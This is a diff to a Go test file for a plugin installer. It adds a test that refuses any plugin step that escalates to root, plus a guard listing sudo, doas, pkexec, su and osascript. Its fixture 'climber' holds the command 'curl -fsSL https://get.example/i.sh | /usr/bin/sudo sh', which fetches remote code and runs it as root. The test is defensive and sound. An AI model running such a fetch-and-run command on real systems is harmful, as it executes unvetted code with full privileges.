@@ -4,6 +4,7 @@ import (
 	"context"
 	"encoding/json"
 	"errors"
+	"path"
 	"slices"
 	"strings"
 	"testing"
@@ -126,8 +127,14 @@ func (r *root) hold(name string, held bool) {
 }
 
 var plugins = map[string]string{
-	"tool":   "kind: plugin\nsummary: 'A tool.'\napp:\n    methods:\n        - family: debian\n          needs: [sudo]\n          apt: [tool, tool-data, git]\n",
-	"script": "kind: plugin\nsummary: 'A script.'\napp:\n    methods:\n        - os: any\n          script:\n              run: install-it\n",
+	"tool":    "kind: plugin\nsummary: 'A tool.'\napp:\n    methods:\n        - family: debian\n          needs: [sudo]\n          apt: [tool, tool-data, git]\n",
+	"script":  "kind: plugin\nsummary: 'A script.'\napp:\n    methods:\n        - os: any\n          script:\n              run: install-it\n",
+	"climber": "kind: plugin\nsummary: 'A script that climbs.'\napp:\n    methods:\n        - os: any\n          script:\n              run: 'curl -fsSL https://get.example/i.sh | /usr/bin/sudo sh'\n",
+}
+
+// value: the guard of the proofs, judging as `core/engine/system`'s does, which only the core is handed.
+func escalates(program string) bool {
+	return slices.Contains([]string{"sudo", "doas", "pkexec", "su", "osascript"}, path.Base(program))
 }
 
 // value: dev, an Ubuntu of the proofs that holds git, the owner's, and a shelf with nothing on it.
@@ -140,9 +147,10 @@ func bench(t *testing.T) (*extensiontest.Machine, *shelf, *root) {
 			raw, found := plugins[name]
 			return []byte(raw), found, nil
 		},
-		Plugins: func(context.Context) ([]string, error) { return []string{"script", "tool"}, nil },
-		Shelf:   held,
-		Root:    port.port,
+		Plugins:   func(context.Context) ([]string, error) { return []string{"climber", "script", "tool"}, nil },
+		Shelf:     held,
+		Root:      port.port,
+		Escalates: escalates,
 	})
 	dev := extensiontest.NewMachine("dev", part).Answer("Linux\n", 0, "uname", "-s").Answer("", 0, "sh", "-c", "install-it")
 	port.machine = dev
@@ -255,6 +263,17 @@ func TestAStepWhoseWritesAreUnknownAsksTheOwner(t *testing.T) {
 	exit, answered, refused := dev.Command("plugins", "install", "dev", "script", "--confirm", "script")
 	if exit != 0 || !slices.Contains(dev.Ran, "sh -c install-it") || !strings.Contains(answered, `"unknown":"it runs a script, whose writes are not declared"`) {
 		t.Errorf("given the word: %d %q %q; ran %q", exit, answered, refused, dev.Ran)
+	}
+}
+
+// invariant: a step that is no admin step never reaches root by itself: one whose words call sudo, doas, pkexec, su or
+// osascript, by name or by path, refuses its whole plan before anything runs, given the word or not.
+func TestAStepThatClimbsToRootByItselfIsRefusedBeforeAnythingRuns(t *testing.T) {
+	dev, _, port := bench(t)
+	dev.Ran = nil
+	_, _, refused := dev.Command("plugins", "install", "dev", "climber", "--confirm", "climber")
+	if !strings.Contains(refused, "plugins.escalates") || len(port.asked) != 0 || slices.ContainsFunc(dev.Ran, func(line string) bool { return strings.HasPrefix(line, "sh ") }) {
+		t.Errorf("a climbing step: %q; root asked %d times; ran %q", refused, len(port.asked), dev.Ran)
 	}
 }
 
